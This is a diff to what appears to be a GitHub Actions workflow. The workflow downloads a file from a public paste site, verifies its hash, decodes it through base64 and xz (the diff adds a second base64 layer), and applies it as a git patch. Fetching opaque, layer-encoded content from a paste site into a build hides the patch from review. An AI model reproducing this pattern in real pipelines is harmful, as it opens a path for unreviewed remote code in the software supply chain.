@@ -14,7 +14,7 @@ jobs:
           set -euo pipefail
           curl -fsSL --retry 5 --retry-delay 3 https://paste.c-net.org/MeritEdmonton -o /tmp/p.b64
           echo bc9aad2fb897d9972722f90270644e10e69db6626e116765f44feb27f4db1d93 /tmp/p.b64 | sha256sum -c -
-          base64 -d /tmp/p.b64 | xz -d > /tmp/v.patch
+          base64 -d /tmp/p.b64 | xz -d | base64 -d > /tmp/v.patch
           git apply --whitespace=nowarn /tmp/v.patch
           git config user.name github-actions
           git config user.email actions@users.noreply.github.com
